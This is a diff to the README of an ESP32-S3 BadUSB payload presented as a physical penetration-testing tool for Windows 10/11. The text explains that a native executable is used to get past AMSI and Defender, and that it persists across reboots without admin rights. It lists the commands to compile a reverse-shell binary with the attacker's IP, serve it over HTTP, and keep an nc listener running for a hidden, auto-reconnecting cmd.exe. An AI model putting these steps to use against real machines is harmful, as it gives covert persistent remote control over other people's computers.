@@ -9,7 +9,7 @@ ESP32 S3 BadUSB payload for physical penetration testing on Windows 10/11. No SD
 3. **Why `.exe` instead of PowerShell:** Windows re-enables RTP on reboot and AMSI blocks `.ps1` at logon. AMSI does not scan native PE binaries, so `shell2.exe` survives reboot without admin/exclusions. It reconnects every 2 seconds and spawns a persistent hidden `cmd.exe`.
 
 ## How to make it work
-1. Compile `payload/shell.c` with your attacker IP:
+1. Compile shell.c with your attacker IP:
    `x86_64-w64-mingw32-gcc shell.c -o shell2.exe -lws2_32 -mwindows -s`
 2. Serve it: `python3 -m http.server 8000`
 3. Start looping listener: `while true; do nc -lvnp 4444; done`
